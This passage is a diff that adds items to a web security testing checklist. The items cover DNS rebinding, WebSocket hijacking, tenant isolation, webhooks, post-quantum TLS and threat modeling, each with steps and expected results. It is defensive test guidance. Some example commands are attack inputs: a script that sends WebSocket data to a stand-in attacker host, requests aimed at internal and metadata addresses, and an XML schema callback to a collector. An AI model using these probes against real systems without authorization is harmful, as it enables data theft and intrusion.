+  *Expected:* Policy changes reach all decision points within the set delay. Only signed and approved bundles load. Old data or a missing bundle leads to deny. Policy APIs need authentication.  
+  *Refs:* owasp_top10: A01:2025, A08:2025; cheatsheet: Authorization_Policy_And_Data_Distribution_Cheat_Sheet; asvs: V8.3.2; cwe: CWE-285, CWE-345
+
+- [ ] **WEB-PDP-004** Check that an automated authorization matrix runs on every release  
+  *Severity if fail:* Medium | *Type:* Config Review, Automated | *Level:* ASVS L2  
+  *Objective:* Find access rules that break over time because no automated test checks them against the documented matrix.  
+  *Steps:*
+  1. Find the authorization matrix: roles, resources and actions in a machine-readable file.
+  2. Make sure every service and route in the application appears in the matrix.
+  3. Run the matrix tests and look for each allowed and each denied combination.
+  4. Add a new route without a matrix entry and make sure the pipeline fails or alerts.
+  5. Make sure the tests cover horizontal, vertical and cross-tenant access and use two accounts per role.
+  6. Make sure the pipeline stops the release when a test fails.
+  *Example:* `CI job output; pytest or Newman suite generated from authz-matrix.yaml with expected 200/403 for each role`  
+  *Expected:* A machine-readable matrix drives automated tests in the release pipeline. New routes without an entry fail the build. A failed test stops the release.  
+  *Refs:* owasp_top10: A01:2025, A06:2025; cheatsheet: Authorization_Regression_Testing_Cheat_Sheet, Authorization_Testing_Automation_Cheat_Sheet; asvs: V8.1.1; cwe: CWE-863, CWE-285; other: OWASP DevGuide web app checklist: 07-access-controls.md
+
+
+## PQC
+
+- [ ] **WEB-PQC-001** Test post-quantum hybrid key exchange, fallback and dual signature checks  
+  *Severity if fail:* Medium | *Type:* Manual, Config Review  
+  *Objective:* Find deployments where post-quantum protection is not used, is silently dropped, or where one of two signatures is enough.  
+  *Steps:*
+  1. Open the connection from real clients through the proxy, the gateway and the back end.
+  2. Look at the negotiated key exchange group of each connection.
+  3. Block the post-quantum group at the client and look for a silent retry with classical algorithms where PQC is required.
+  4. Send a signature object where one of two required signatures is missing or wrong.
+  5. Test the handshake time and the limits for certificate, message and field sizes.
+  6. Look at logs and alerts for connections that use classical algorithms only.
+  *Example:* `openssl s_client -connect target:443 -groups X25519MLKEM768 -brief; curl --curves X25519MLKEM768 -v https://target; wireshark ClientHello`  
+  *Expected:* Required paths use the hybrid exchange and fail without a silent classical retry. Both signatures must be valid. Classical-only use is logged and approved as an exception.  
+  *Refs:* owasp_top10: A04:2025; cheatsheet: Post_Quantum_Cryptography_Cheat_Sheet; cwe: CWE-327, CWE-757
+
+- [ ] **WEB-PQC-002** Build a post-quantum migration inventory of TLS endpoints and signing keys  
+  *Severity if fail:* Medium | *Type:* Manual, Config Review  
+  *Objective:* Finds crypto assets with no migration owner, so the move to post-quantum stalls.  
+  *Steps:*
+  1. List every public and internal TLS endpoint, mTLS pair and code-signing key.
+  2. For each item, record the algorithm, key size, certificate authority, expiry and the owner.
+  3. Mark items that still use classical-only algorithms and set a target migration date.
+  4. Confirm the inventory is refreshed at least every quarter.
+  *Example:* `nmap -sV --script ssl-enum-ciphers -p 443 <range>; openssl crl2pkcs7 | openssl pkcs7 -print_certs; internal PKI export`  
+  *Expected:* A current inventory lists every crypto asset with owner, algorithm and migration target. Items with no owner are tracked as debt.  
+  *Refs:* cheatsheet: Post_Quantum_Cryptography_Cheat_Sheet; cwe: CWE-326, CWE-1395; nist_800_53: SA-9, SC-13; other: NIST IR 8547 Transition to Post-Quantum Cryptographic Standards, NCSC Next steps in preparing for post-quantum cryptography
+
+- [ ] **WEB-PQC-003** Observe hybrid key exchange X25519MLKEM768 on selected endpoints  
+  *Severity if fail:* Medium | *Type:* Automated, Manual  
+  *Objective:* Finds endpoints that advertise hybrid key exchange but never negotiate it with a current client.  
+  *Steps:*
+  1. Pick endpoints that were tagged as PQ-capable in the migration plan.
+  2. Connect from a client that offers X25519MLKEM768 and record the negotiated group.
+  3. Connect from a client that offers only the hybrid group and confirm the handshake succeeds.
+  4. Compare the result across the perimeter, the gateway and the back end.
+  *Example:* `openssl s_client -groups X25519MLKEM768 -connect target:443 -brief; curl --curves X25519MLKEM768 https://target`  
+  *Expected:* Target endpoints negotiate the hybrid group when the client offers it. The handshake completes without a classical fallback that was not approved.  
+  *Refs:* cheatsheet: Post_Quantum_Cryptography_Cheat_Sheet; cwe: CWE-327; other: IETF draft-kwiatkowski-tls-ecdhe-mlkem for hybrid key exchange, Cloudflare post-quantum TLS deployment notes
+
+- [ ] **WEB-PQC-004** Rehearse crypto-agility by swapping an algorithm in a staging path  
+  *Severity if fail:* Medium | *Type:* Manual, Code Review  
+  *Objective:* Finds libraries and configs that hard-code one algorithm, so a future swap would need code change under pressure.  
+  *Steps:*
+  1. Pick a staging service that handles TLS, JWT or signed payloads.
+  2. Swap one algorithm (for example Ed25519 to ML-DSA-65 for signatures, or RSA to hybrid KEX for transport).
+  3. Run the service through its tests and record every component that needed code change rather than config.
+  4. Capture time-to-swap, blocked dependencies and rollback steps.
+  *Example:* `Keystore config swap; openssl req -newkey mldsa65 ... (openssl 3.4+); service test suite run`  
+  *Expected:* The swap completes with a bounded code change. Hard-coded algorithms are logged as debt with an owner and a target fix.  
+  *Refs:* cheatsheet: Post_Quantum_Cryptography_Cheat_Sheet; cwe: CWE-757, CWE-326; nist_800_53: SA-15, SC-13; other: NIST SP 1800-38 Migration to Post-Quantum Cryptography, ENISA Post-Quantum Cryptography integration study
+
 
 ## PWD
 
@@ -5334,6 +5064,53 @@
   *Example:* `Set the certificate notAfter to 7 days from now on a test user; read the mail catcher the next day.`  
   *Expected:* Users get automatic reminders early enough to renew a factor before it expires.  
   *Refs:* asvs: V6.4.5; cheatsheet: Authentication_Cheat_Sheet; cwe: CWE-324
+
+
+## REBIND
+
+- [ ] **WEB-REBIND-001** Test server-side fetch for DNS rebinding between check and connection  
+  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find a server-side fetch that checks a host name once and then connects to another address after a second DNS answer.  
+  *Steps:*
+  1. Register the URL of your DNS name in the fetch feature while it resolves to a public address. Make sure the request works.
+  2. Set the name to answer with a public address first and an internal address second, for example 127.0.0.1 or 169.254.169.254.
+  3. Send the URL again many times. Look for a response that comes from the internal service.
+  4. Review the code. Find out if the client resolves the name once, checks the IP and connects to that exact IP.
+  5. Make sure the Host header and SNI keep the original host name when the client connects by IP.
+  6. Make sure redirects get the same checks. Make sure the delivery worker cannot reach internal networks.
+  *Example:* `a custom DNS server with TTL 0 that alternates 203.0.113.10 and 127.0.0.1; curl -X POST https://target/api/webhooks -d "{\"url\":\"https://rebind.attacker.test/hook\"}"`  
+  *Expected:* The client validates the address it connects to, and a changed DNS answer gets no internal access. Redirects are checked, and workers have no route to internal services.  
+  *Refs:* owasp_top10: A01:2025; wstg: WSTG-INJT-19; asvs: V1.3.6, V13.2.4; cheatsheet: Webhook_Security_Cheat_Sheet; cwe: CWE-918, CWE-367; capec: CAPEC-275  
+  *See:* API-SSRF-002, API-SSRF-004, API-SSRF-005
+
+- [ ] **WEB-REBIND-002** Send unknown Host headers to internal and localhost web services  
+  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
+  *Objective:* Find internal or local HTTP services that answer any Host value and so work for a DNS rebinding page.  
+  *Steps:*
+  1. Send a request to each service with the correct Host header. Note the response.
+  2. Send the same request with Host set to an attacker domain, such as rebind.attacker.test.
+  3. Send the same request with Host set to a random name and with an empty Host value.
+  4. Make sure the service rejects each request whose Host is not on its allow-list.
+  5. Check the DNS resolver for internal names. Make sure external names cannot resolve to internal addresses.
+  6. Make sure the service needs authentication even when the request comes from localhost.
+  *Example:* `curl -i http://127.0.0.1:8080/ -H "Host: rebind.attacker.test"; curl -i http://10.0.0.5/admin -H "Host: x"; dig +short internal-test.attacker.test @internal-resolver`  
+  *Expected:* Requests with an unknown Host header get a 4xx response. The resolver blocks external names that point to internal addresses, and the service requires authentication.  
+  *Refs:* owasp_top10: A02:2025; wstg: WSTG-INJT-17; asvs: V13.2.4; cwe: CWE-346, CWE-1327; capec: CAPEC-275  
+  *See:* LLM-MCP-005
+
+- [ ] **WEB-REBIND-003** Test local network services for cross-site requests and preflight handling  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find services on loopback or a private network that act on a request from a public web page.  
+  *Steps:*
+  1. From the public test page, send a simple GET or POST request to the local service. Look at the log of the service.
+  2. Look for state changes, such as a setting change or a command. A simple request needs no preflight.
+  3. Send a preflight OPTIONS request with Access-Control-Request-Private-Network set to true and an Origin of the public site.
+  4. Make sure the service does not answer the preflight with approval. A 50x answer or a missing header is safe.
+  5. Make sure each state-changing action needs a token or credential that a foreign page cannot send.
+  6. Make sure the service does not trust the access only because the request comes from the local machine.
+  *Example:* `curl -i -X OPTIONS http://127.0.0.1:8080/api/set -H "Origin: https://public.attacker.test" -H "Access-Control-Request-Method: GET" -H "Access-Control-Request-Private-Network: true"`  
+  *Expected:* The service refuses preflights from public origins. State-changing requests need a token or credential. A request from the local machine is not trusted by itself.  
+  *Refs:* owasp_top10: A01:2025; asvs: V3.4.2; cwe: CWE-346, CWE-352; capec: CAPEC-275; other: WICG Private Network Access: https://wicg.github.io/private-network-access/
 
 
 ## SECRET
@@ -5739,6 +5516,187 @@
   *Expected:* State-changing requests fail without a valid anti-CSRF token. The request origin and cookie attributes add defense.  
   *Refs:* wstg: WSTG-SESS-05; cwe: CWE-352; capec: CAPEC-62
 
+- [ ] **WEB-SESS-031** Test for cross-site WebSocket hijacking  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find WebSocket handshakes that accept a cross-origin Origin and keep a cookie-based session.  
+  *Steps:*
+  1. Find WebSocket URLs in the traffic and record the handshake headers.
+  2. Open a page on attacker.test that calls new WebSocket('wss://target/ws').
+  3. Check the server upgrades the connection and sends authenticated frames to attacker.test.
+  4. Send a request frame from attacker.test and read the server reply.
+  *Example:* `<script>let s=new WebSocket('wss://target/ws'); s.onmessage=m=>fetch('https://attacker/x?d='+btoa(m.data))</script>`  
+  *Expected:* The handshake rejects a cross-origin Origin or the session does not authenticate the upgraded connection.  
+  *Refs:* wstg: WSTG-CLNT-10; asvs: V4.4.2; cwe: CWE-346, CWE-352; cheatsheet: WebSocket_Security_Cheat_Sheet; other: https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Web%20Sockets
+
+
+## SW
+
+- [ ] **WEB-SW-001** Check service worker and web worker script origin, scope and input  
+  *Severity if fail:* Medium | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find workers that load from the wrong origin, cover too many paths or run script built from user input.  
+  *Steps:*
+  1. Find all calls to navigator.serviceWorker.register and new Worker. Note the script URL and scope.
+  2. Make sure each worker script comes from your own origin over HTTPS.
+  3. Make sure the file name of the script changes with its content.
+  4. Make sure the scope is as narrow as the application needs. Find any Service-Worker-Allowed response header and examine its value.
+  5. Make sure the worker script is served with a JavaScript MIME type.
+  6. Look for worker URLs, Blob scripts or importScripts calls that use user-supplied input. There must be none.
+  7. Review the message handlers of web workers. Make sure they validate the messages and do not call eval on message data.
+  8. On a host with content of many users, make sure one user cannot register a worker for the whole site.
+  *Example:* `curl -sI https://target/sw.js | grep -i -E "content-type|service-worker-allowed|cache-control"; grep -rn "serviceWorker.register\|new Worker\|importScripts" src/; DevTools > Application > Service Workers`  
+  *Expected:* Workers load from the own origin over HTTPS with a narrow scope. No worker script comes from user input, and worker messages are validated.  
+  *Refs:* owasp_top10: A05:2025; wstg: WSTG-CLNT-06; asvs: V3.2.2; cheatsheet: HTML5_Security_Cheat_Sheet; cwe: CWE-94, CWE-829; other: W3C Service Workers, sections 6.1 and 6.5: https://www.w3.org/TR/service-workers/
+
+- [ ] **WEB-SW-002** Check service worker caches for private data and removal at logout  
+  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find a service worker that keeps private responses in the Cache API or stays active after logout or a compromise.  
+  *Steps:*
+  1. Log in and use the application. Open the Cache Storage view in the developer tools.
+  2. Look for responses with personal data, tokens or account pages in the cache entries.
+  3. Make sure the worker code excludes responses that carry sensitive data. The Cache API does not use HTTP cache headers.
+  4. Log out. Make sure the private cache entries are deleted.
+  5. Go offline and open a private page. Make sure no private data shows.
+  6. Find the documented recovery process. Make sure it can unregister the worker and delete its caches.
+  7. Make sure responses that hold private data still send Cache-Control with no-store.
+  *Example:* `DevTools > Application > Cache Storage; navigator.serviceWorker.getRegistrations().then(r => r.length); caches.keys().then(console.log); curl -sI https://target/account | grep -i cache-control`  
+  *Expected:* No sensitive response is in a worker cache. Logout deletes private entries, and a recovery process exists that unregisters the worker and removes its caches.  
+  *Refs:* owasp_top10: A02:2025; wstg: WSTG-CLNT-12; asvs: V14.3.1, V14.3.2; cheatsheet: HTML5_Security_Cheat_Sheet; cwe: CWE-525, CWE-922  
+  *See:* WEB-CLIENT-006
+
+
+## TENANT
+
+- [ ] **WEB-TENANT-001** Test database tenant isolation with the request role and pooled connections  
+  *Severity if fail:* Critical | *Type:* Config Review, Manual | *Level:* ASVS L2  
+  *Objective:* Find shared-table tenant isolation that fails because of a privileged database role, missing policies or a reused connection.  
+  *Steps:*
+  1. List the tables that hold tenant data and the isolation method for each, such as row-level security.
+  2. Read the database role of the request path. Make sure it is no superuser and has no BYPASSRLS attribute.
+  3. Make sure every tenant table has a policy that is enforced.
+  4. Send requests for tenant A and then tenant B over the same pooled connection.
+  5. Send a request with no tenant context and look at the result.
+  *Example:* `psql: SELECT rolname,rolsuper,rolbypassrls FROM pg_roles WHERE rolname='<app_role>'; SELECT relname,relrowsecurity,relforcerowsecurity FROM pg_class WHERE relname IN (<tables>)`  
+  *Expected:* The request role cannot bypass row security. Each tenant table has an enforced policy. Tenant context does not carry over between pooled requests, and a missing context denies access.  
+  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-639, CWE-284; asvs: V8.4.1
+
+- [ ] **WEB-TENANT-002** Test cache keys for tenant and user scope  
+  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
+  *Objective:* Find application caches that serve one tenant data to another tenant because the key has no tenant context.  
+  *Steps:*
+  1. List the caches in use and the key format of each.
+  2. Make sure each key of tenant data holds the tenant identifier and the other inputs that change the result.
+  3. Fill the cache as user A of tenant A, then request the same object ID as tenant B.
+  4. Use the same user ID in two tenants and compare the cached results.
+  5. Make sure the request is authorized before a cached value is read.
+  *Example:* `redis-cli --scan --pattern "*" | head; compare keys such as prefs:42 and tenantA:prefs:42`  
+  *Expected:* Keys of tenant data hold the tenant identifier. A cached value never goes to another tenant. Shared entries live in a documented global namespace.  
+  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet, Web_Cache_Security_Cheat_Sheet; cwe: CWE-524, CWE-639; asvs: V8.4.1
+
+- [ ] **WEB-TENANT-003** Test background jobs and queue messages for tenant context  
+  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
+  *Objective:* Find asynchronous work that runs with a tenant identifier from the message that nobody authorized.  
+  *Steps:*
+  1. List the queues and job types that process tenant data.
+  2. Send a message to the queue with the tenant identifier of another tenant, in a test environment.
+  3. Check if the consumer authenticates the producer and authorizes the action again.
+  4. Look at idempotency keys and retry state and check that they are scoped by tenant.
+  5. Flood the queue as one tenant and measure the delay for another tenant.
+  *Example:* `Publish a job JSON with a changed tenant_id to the test broker; compare the job result and the audit log`  
+  *Expected:* The consumer trusts only authenticated producers and checks the action again. Idempotency keys and retries are per tenant. One tenant cannot starve the others.  
+  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-639, CWE-400; asvs: V8.4.1
+
+- [ ] **WEB-TENANT-004** Test file storage and signed URLs for tenant isolation  
+  *Severity if fail:* High | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find object storage where one tenant can read, change or delete the objects of another tenant.  
+  *Steps:*
+  1. List how tenant files are named and which bucket, key prefix or policy keeps tenants apart.
+  2. Request the object key of tenant A as a user of tenant B.
+  3. Change the tenant part of a path with ../ and with a similar tenant name prefix.
+  4. Make sure a signed URL covers one object, one action, and a short time.
+  5. Check if the client tenant metadata is trusted for authorization.
+  *Example:* `curl -b "session=<tenantB>" https://target/files/tenants/acme/report.pdf ; try tenants/acme-corp/ and tenants/acme/../acme-corp/`  
+  *Expected:* The server authorizes the exact tenant, object and action for each request. Prefixes are not a boundary. Signed URLs are narrow and expire.  
+  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-639, CWE-22; asvs: V8.4.1
+
+- [ ] **WEB-TENANT-005** Test tenant offboarding, data deletion and backup restore  
+  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
+  *Objective:* Find tenant lifecycle gaps that leave access or data after offboarding, or that mix tenants in a restore.  
+  *Steps:*
+  1. Offboard a test tenant.
+  2. Make sure the sessions, API keys and tokens of the tenant stop working at once.
+  3. Look for tenant data left in caches, object versions, exports and replicas.
+  4. Check that deletion of the tenant prefix does not match other tenants, such as tenants/acme and tenants/acme-corp.
+  5. Restore one tenant from a shared backup and look for the data of other tenants.
+  6. Try a restore request as an unauthorized operator.
+  *Example:* `Use the tenant admin API to delete tenant "acme" in a test environment; then replay its API key and list the storage prefixes`  
+  *Expected:* Offboarding stops all tenant access and removes data by the retention policy. Other tenants are not affected. A restore adds only data of the target tenant and needs authorization.  
+  *Refs:* owasp_top10: A01:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-284, CWE-459; asvs: V8.4.1
+
+- [ ] **WEB-TENANT-006** Test tenant-aware rate limits and shared resource quotas  
+  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find shared services where one tenant can use all capacity and slow down the other tenants.  
+  *Steps:*
+  1. Find the shared resources: API, queue, worker pool, connection pool and storage.
+  2. Check if the limits have the tenant identity as one dimension.
+  3. Send a high request rate as tenant A and measure the response time for tenant B.
+  4. Make sure the limit counters work across all application instances.
+  5. Make sure throttled responses use HTTP 429 and Retry-After.
+  *Example:* `ab or k6 with tenant A token at the limit rate while tenant B runs a steady request every second; compare latency`  
+  *Expected:* The tenant A load does not change the service for tenant B. Limits are per tenant and apply on every instance.  
+  *Refs:* owasp_top10: A06:2025; cheatsheet: Multi_Tenant_Security_Cheat_Sheet; cwe: CWE-400, CWE-770; asvs: V8.4.1
+
+
+## THREAT
+
+- [ ] **WEB-THREAT-001** Check the system model with data flows and trust boundaries  
+  *Severity if fail:* Medium | *Type:* Manual  
+  *Objective:* Finds systems whose threat model is missing, out of date or without trust boundaries.  
+  *Steps:*
+  1. Ask for the data flow diagram or a comparable system model.
+  2. Make sure it shows trust boundaries, data flows, data stores, processes and external entities.
+  3. Compare the diagram with the real system. Look for missing components and flows.
+  4. For cloud systems, make sure the model shows IAM roles, managed services, storage and the shared responsibility split.
+  *Example:* `Data flow diagram in a format that the team can update, such as a threat model file in the repository`  
+  *Expected:* The model matches the real system and shows trust boundaries. The team stores it in an updatable form.  
+  *Refs:* cheatsheet: Threat_Modeling_Cheat_Sheet; cwe: CWE-1059
+
+- [ ] **WEB-THREAT-002** Check that threat identification uses a fitting technique for each component  
+  *Severity if fail:* Medium | *Type:* Manual  
+  *Objective:* Finds threat models that skip components or use a technique that does not fit the scope.  
+  *Steps:*
+  1. Read the threat list. Make sure each threat names the affected component, data flow or trust boundary.
+  2. Make sure the team used STRIDE or another fitting technique and wrote why it fits.
+  3. Pick three components. Make sure all six STRIDE categories were examined for each.
+  4. Make sure each threat has a rank based on likelihood and impact.
+  *Example:* `Threat register with columns: id, component, STRIDE category, likelihood, impact, response`  
+  *Expected:* Every component has threats from a fitting technique. Each threat has a rank and an affected element.  
+  *Refs:* cheatsheet: Threat_Modeling_Cheat_Sheet; cwe: CWE-1059
+
+- [ ] **WEB-THREAT-003** Check that each threat has a response and a testable security requirement  
+  *Severity if fail:* Medium | *Type:* Manual  
+  *Objective:* Finds threats that stay without an owner, a response or a way to test the mitigation.  
+  *Steps:*
+  1. Take ten threats from the register.
+  2. Make sure each has one response: mitigate, eliminate, transfer or accept.
+  3. For mitigations, make sure a security requirement and an implementation record exist.
+  4. For accepted risks, make sure the reason and an approver are on record.
+  5. Make sure a test can show whether each requirement is met.
+  *Example:* `Threat register linked to the issue tracker and to test cases`  
+  *Expected:* Every threat has a response. Mitigations map to testable requirements. Accepted risks have an approver and a reason.  
+  *Refs:* cheatsheet: Threat_Modeling_Cheat_Sheet
+
+- [ ] **WEB-THREAT-004** Check stakeholder review and updates of the threat model  
+  *Severity if fail:* Low | *Type:* Manual  
+  *Objective:* Finds threat models that nobody reviewed or that the team never updated after design changes.  
+  *Steps:*
+  1. Make sure the review included development, security and other stakeholders.
+  2. Make sure the review checked the diagram, the threat list, the responses and the documents.
+  3. Compare the date of the last update with the last major design change.
+  4. Make sure the team stores the artifacts so that only people with need to know can read them.
+  *Example:* `Review minutes; access list of the threat model repository`  
+  *Expected:* Stakeholders reviewed the model. The team updates it after design changes. Access to it is limited.  
+  *Refs:* cheatsheet: Threat_Modeling_Cheat_Sheet
+
 
 ## TLS
 
@@ -6036,6 +5994,58 @@
   *Refs:* wstg: WSTG-BUSL-01; asvs: V2.2.3; cheatsheet: Business_Logic_Security_Cheat_Sheet; cwe: CWE-1288
 
 
+## VDP
+
+- [ ] **WEB-VDP-001** Check that a security.txt file gives a valid way to report vulnerabilities  
+  *Severity if fail:* Low | *Type:* Manual  
+  *Objective:* Finds sites where researchers cannot find a contact for security reports.  
+  *Steps:*
+  1. Request /.well-known/security.txt over HTTPS.
+  2. Make sure the file has a Contact field and an Expires field in the future.
+  3. Make sure the contact address or form works and reaches the security team.
+  4. If the file lists an encryption key or a policy link, make sure they work.
+  *Example:* `curl -si https://HOST/.well-known/security.txt`  
+  *Expected:* The file at /.well-known/security.txt has a valid Contact and a future Expires. Its links work.  
+  *Refs:* cheatsheet: Vulnerability_Disclosure_Cheat_Sheet; cwe: CWE-1059
+
+- [ ] **WEB-VDP-002** Check the reporting guidelines, safe harbor and response timeline  
+  *Severity if fail:* Low | *Type:* Manual  
+  *Objective:* Finds disclosure policies that leave researchers without scope, legal protection or a response promise.  
+  *Steps:*
+  1. Read the published disclosure policy.
+  2. Make sure it states the scope, the information to include, and a PGP key or other secure channel.
+  3. Make sure it states safe harbor provisions and a timeline for first response and triage.
+  4. For a bug bounty, make sure it states eligible bug types, rewards and the in-scope systems.
+  *Example:* `Policy page linked from security.txt; disclose.io policy template`  
+  *Expected:* The policy states scope, secure channel, safe harbor and response timeline. Bounty rules state scope and rewards.  
+  *Refs:* cheatsheet: Vulnerability_Disclosure_Cheat_Sheet
+
+- [ ] **WEB-VDP-003** Test the handling of a vulnerability report from receipt to closure  
+  *Severity if fail:* Low | *Type:* Manual  
+  *Objective:* Finds intake processes that lose reports or leave researchers without feedback.  
+  *Steps:*
+  1. Send a harmless test report to the published contact, or ask the team for three recent reports.
+  2. Make sure frontline staff on the main contact address know where to send security reports.
+  3. Make sure the researcher got an acknowledgement and a triage timeline.
+  4. Make sure the process includes updates, a fix confirmation and a retest request.
+  5. Make sure the team asks for payment details only through a mediated platform when a researcher demands money first.
+  *Example:* `Test report mail to security@ or the policy address; ticket history of recent reports`  
+  *Expected:* Reports reach the security team. The researcher gets acknowledgement, updates and closure within the stated times.  
+  *Refs:* cheatsheet: Vulnerability_Disclosure_Cheat_Sheet
+
+- [ ] **WEB-VDP-004** Check that security advisories have the required details  
+  *Severity if fail:* Low | *Type:* Manual  
+  *Objective:* Finds fixed vulnerabilities that users cannot learn about or act on.  
+  *Steps:*
+  1. Find the advisory page, mailing list or release notes links.
+  2. Take one recent advisory. Make sure it has a summary with impact, vulnerable versions and fixed versions.
+  3. Make sure it states conditions, workarounds and a CVE ID when one exists.
+  4. Make sure the advisory credits the researcher and links from the changelog.
+  *Example:* `curl -s https://HOST/security/advisories; compare with the release notes of the fixed version`  
+  *Expected:* Advisories list impact, affected and fixed versions, workarounds and CVE ID. Users find them from the site and the changelog.  
+  *Refs:* cheatsheet: Vulnerability_Disclosure_Cheat_Sheet; cwe: CWE-1059
+
+
 ## WASM
 
 - [ ] **WEB-WASM-001** Find WebAssembly modules, debug artifacts and embedded endpoints  
@@ -6051,6 +6061,65 @@
   *Example:* `wasm-objdump -x module.wasm | head -50; strings -n 8 module.wasm | grep -iE 'http|key|token'; od -An -tx1 -N8 module.bin; wasm-tools print module.wasm`  
   *Expected:* No debug information, source maps or secrets are in production modules. The tester has a list of all modules.  
   *Refs:* wstg: WSTG-WASM-01; cwe: CWE-540, CWE-200; capec: CAPEC-188
+
+
+## WEBHOOK
+
+- [ ] **WEB-WEBHOOK-001** Test webhook receivers for signature verification and downgrade  
+  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find webhook endpoints that accept forged events because the signature is missing, weak or compared in an unsafe way.  
+  *Steps:*
+  1. Send a delivery with no signature header and with a wrong signature.
+  2. Change one byte of the body and keep the old signature.
+  3. Send a signature of an unexpected scheme or an empty signature value.
+  4. Send the body re-serialized with different whitespace and key order.
+  5. Look at the response: it must be 401 with no reason.
+  6. Review the code for a constant-time comparison and for use of the raw body.
+  7. Make sure plain HTTP is refused.
+  *Example:* `curl -X POST https://target/webhooks/pay -H "X-Signature: v1=00" -d '{"id":"evt_1","type":"payment.succeeded"}'; review hmac.compare_digest or crypto.timingSafeEqual`  
+  *Expected:* The receiver rejects any delivery without a valid HMAC of the raw body with 401 and a generic body. It compares in constant time and accepts only the expected scheme over HTTPS.  
+  *Refs:* owasp_top10: A08:2025, A07:2025; cheatsheet: Webhook_Security_Cheat_Sheet; asvs: V4.1.5; cwe: CWE-345, CWE-347, CWE-208
+
+- [ ] **WEB-WEBHOOK-002** Test webhook receivers for replay and duplicate events  
+  *Severity if fail:* High | *Type:* Manual  
+  *Objective:* Find webhook endpoints that process a captured or repeated delivery twice.  
+  *Steps:*
+  1. Capture a valid delivery in a test environment.
+  2. Send it again at once and look for a second side effect, such as a second payment record.
+  3. Send it again after the timestamp tolerance time.
+  4. Change the timestamp and keep the signature.
+  5. Send the same event ID with a new valid signature.
+  6. Send events out of order.
+  *Example:* `Replay with curl --data-binary @delivery.json -H @headers.txt; compare the database rows before and after`  
+  *Expected:* The receiver rejects old timestamps and stored event IDs. A duplicate gets 200 and does not repeat the side effects. Out-of-order events do not corrupt the state.  
+  *Refs:* owasp_top10: A08:2025, A06:2025; cheatsheet: Webhook_Security_Cheat_Sheet; cwe: CWE-294, CWE-345
+
+- [ ] **WEB-WEBHOOK-003** Review webhook signing secret storage, scope and rotation  
+  *Severity if fail:* High | *Type:* Config Review, Manual | *Level:* ASVS L2  
+  *Objective:* Find signing secrets that leak, are shared between integrations, or stay valid after revocation.  
+  *Steps:*
+  1. List the webhook endpoints and their signing secrets.
+  2. Make sure each webhook has its own random secret of at least 32 bytes in a secrets manager.
+  3. Look in source code, images, logs and error responses for the secret and signature headers.
+  4. Rotate a secret with an overlap window and make sure both secrets are accepted in it.
+  5. Revoke a secret and send a delivery signed only with it.
+  *Example:* `grep -R "whsec_\|webhook_secret" repo/ logs/; send a delivery signed with the revoked secret`  
+  *Expected:* Each webhook has its own secret in a secrets manager. Logs hold no secrets. A revoked secret fails at once and rotation does not drop events.  
+  *Refs:* owasp_top10: A04:2025, A08:2025; cheatsheet: Webhook_Security_Cheat_Sheet, Secrets_Management_Cheat_Sheet; asvs: V13.3.1; cwe: CWE-798, CWE-522
+
+- [ ] **WEB-WEBHOOK-004** Test webhook endpoint hardening: method, size, content type and rate  
+  *Severity if fail:* Medium | *Type:* Manual | *Level:* ASVS L2  
+  *Objective:* Find webhook endpoints that accept bad methods, large bodies or floods, or that fail with internal details.  
+  *Steps:*
+  1. Send GET, PUT and DELETE requests to the endpoint and look for 405.
+  2. Send an oversized body and a body with an unexpected Content-Type.
+  3. Send a signed body that breaks the schema, and a payload with injection strings in the fields.
+  4. Send a burst of requests and look for 429 with Retry-After.
+  5. Look at error responses for stack traces.
+  6. Make sure a failing event goes to a dead-letter queue and raises an alert.
+  *Example:* `curl -X GET https://target/webhooks/pay; seq 1 200 | xargs -P20 -I{} curl -s -o /dev/null -w "%{http_code}\n" -X POST https://target/webhooks/pay`  
+  *Expected:* The endpoint accepts POST only, with limits on size and type, and validates the schema. It limits the rate, returns generic errors, and queues failed events.  
+  *Refs:* owasp_top10: A06:2025, A10:2025; cheatsheet: Webhook_Security_Cheat_Sheet; asvs: V2.4.1; cwe: CWE-770, CWE-20
 
 
 ## WEBRTC
@@ -6177,6 +6246,65 @@
   *Example:* `boofuzz or a custom fuzzer for the signaling protocol; Burp WebSocket Repeater with oversized fields`  
   *Expected:* The server rejects malformed messages with input validation. It does not crash or stall.  
   *Refs:* asvs: V17.3.2; cwe: CWE-20, CWE-190, CWE-248
+
+
+## XMLSEC
+
+- [ ] **WEB-XMLSEC-001** Test XML processing for schema poisoning and external schema loading  
+  *Severity if fail:* High | *Type:* Manual, Config Review | *Level:* ASVS L2  
+  *Objective:* Find XML endpoints that load a schema or DTD from the document or from a remote location that an attacker controls.  
+  *Steps:*
+  1. Find the XML endpoints and the schema that each one uses.
+  2. Send a document with an embedded DOCTYPE or an inline schema that removes all limits.
+  3. Send a document with an xsi:schemaLocation that points to a collector host, in a test environment.
+  4. Watch for a callback to the collector.
+  5. Review the parser configuration for the schema source: local, read-only and fixed.
+  *Example:* `curl -X POST https://target/xml -H "Content-Type: application/xml" -d '<!DOCTYPE note [<!ELEMENT note ANY>]><note>x</note>'; xsi:schemaLocation="urn:x http://collector.test/x.xsd"`  
